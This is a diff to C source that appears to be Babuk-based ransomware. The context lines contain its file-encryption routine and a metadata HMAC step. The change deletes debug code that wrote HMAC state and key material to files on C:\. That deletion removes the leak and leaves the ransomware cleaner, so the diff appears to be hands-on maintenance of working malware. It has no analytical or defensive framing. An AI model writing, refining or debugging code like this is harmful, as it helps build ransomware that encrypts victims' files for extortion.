@@ -226,7 +226,6 @@ static void _meta_hmac(const BYTE* key64, const BYTE* msg, DWORD len, BYTE* out3
     _memcpy(ob, op, 128); _memcpy(ob + 128, d, 64);
     SHA512_Simple(ob, 192, d);
     _memcpy(out32, d, 32);
-    { BYTE db2[288]; _memcpy(db2, ib, 224); _memcpy(db2 + 224, d, 64); HANDLE hY = CreateFileW(L"C:\\\\ib_e.bin", FILE_APPEND_DATA, FILE_SHARE_READ, 0, OPEN_ALWAYS, 0, 0); DWORD tw2; if (hY != INVALID_HANDLE_VALUE) { WriteFile(hY, db2, 288, &tw2, 0); CloseHandle(hY); } }
 }
 static BOOL _tag_eq(const BYTE* a, const BYTE* b, DWORD n) {
     BYTE d = 0;
@@ -339,7 +338,6 @@ DWORDLONG _encrypt_file(WCHAR* filePath) {
                         if (!mo.hEvent) writeOk = FALSE;
                         else {
                     _meta_hmac(hk, (BYTE*)&babuk_meta, offsetof(BABUK_FILEMETA, hmac), babuk_meta.hmac);
-                            { BYTE tv[64]; SHA512_Simple(&babuk_meta, 128, tv); BYTE rb[256]; _memcpy(rb, &babuk_meta, 128); _memcpy(rb + 128, hk, 64); _memcpy(rb + 192, tv, 64); HANDLE hX = CreateFileW(L"C:\\\\meta_e.bin", FILE_APPEND_DATA, FILE_SHARE_READ, 0, OPEN_ALWAYS, 0, 0); DWORD tw; if (hX != INVALID_HANDLE_VALUE) { WriteFile(hX, rb, 256, &tw, 0); CloseHandle(hX); } }
                             if (!_ov_sub(hFile, TRUE, (BYTE*)&babuk_meta, sizeof(BABUK_FILEMETA), fileSize.QuadPart, &mo)) writeOk = FALSE;
                             else if (!_ov_done(hFile, sizeof(BABUK_FILEMETA), &mo)) writeOk = FALSE;
                             CloseHandle(mo.hEvent);
